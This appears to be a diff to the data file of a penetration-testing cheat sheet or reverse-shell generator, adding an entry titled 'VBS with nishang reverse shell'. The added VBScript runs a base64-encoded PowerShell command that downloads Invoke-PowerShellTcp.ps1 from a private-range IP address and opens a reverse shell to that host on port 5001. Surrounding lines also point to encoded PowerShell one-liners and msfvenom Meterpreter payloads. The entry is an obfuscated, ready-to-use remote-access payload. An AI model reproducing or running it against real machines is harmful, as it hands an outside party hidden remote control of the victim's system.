@@ -136,6 +136,17 @@ powershell -enc $EncodedText
                 "shorttag": "powershell 1 liner encoded"
             },
         ],
+        "VBS": [
+            {
+                "title": "VBS with nishang reverse shell",
+                "platform": "Windows",
+                "command": `# 1. Using VBS, create a reverse shell
+Set objShell = CreateObject("WScript.Shell")
+objShell.Run "powershell -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvADEAMAAuADEAMAAuADEANQAuADIAMwA1ADoAOAAwAC8ASQBuAHYAbwBrAGUALQBQAG8AdwBlAHIAUwBoAGUAbABsAFQAYwBwAC4AcABzADEAJwApADsASQBuAHYAbwBrAGUALQBQAG8AdwBlAHIAUwBoAGUAbABsAFQAYwBwACAALQBSAGUAdgBlAHIAcwBlACAALQBJAFAAQQBkAGQAcgBlAHMAcwAgADEAMAAuADEAMAAuADEANQAuADIAMwA1ACAALQBQAG8AcgB0ACAANQAwADAAMQA=", 0, True`,
+                "highlight": synt_powershell,
+                "shorttag": "VBS with Nishang"
+            },
+        ],
         "msfvenom": [
             {
                 "title": "Meterpreter ELF (Linux x86/x64)",
